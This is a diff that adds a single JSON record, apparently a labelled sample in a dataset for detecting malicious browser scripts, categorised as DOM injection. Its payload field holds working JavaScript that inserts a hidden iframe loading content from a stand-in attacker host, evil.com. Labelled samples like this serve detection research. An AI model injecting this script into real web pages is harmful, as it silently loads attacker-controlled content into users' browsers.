@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_iframe_injection_1",
+  "preset": "iframe_injection",
+  "description": "Inject hidden iframe with malicious content",
+  "category": "dom_injection",
+  "payload": "var f=document.createElement(\"iframe\");f.style.display=\"none\";f.src=\"https://evil.com/payload\";document.body.appendChild(f)",
+  "payload_hash": "ecd0594e45821e014d98f8c4ef2c885c0f1a8b03976e6788f3a81a6fbc6d2907",
+  "generated_at": "2026-12-27T06:55:58.264415+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
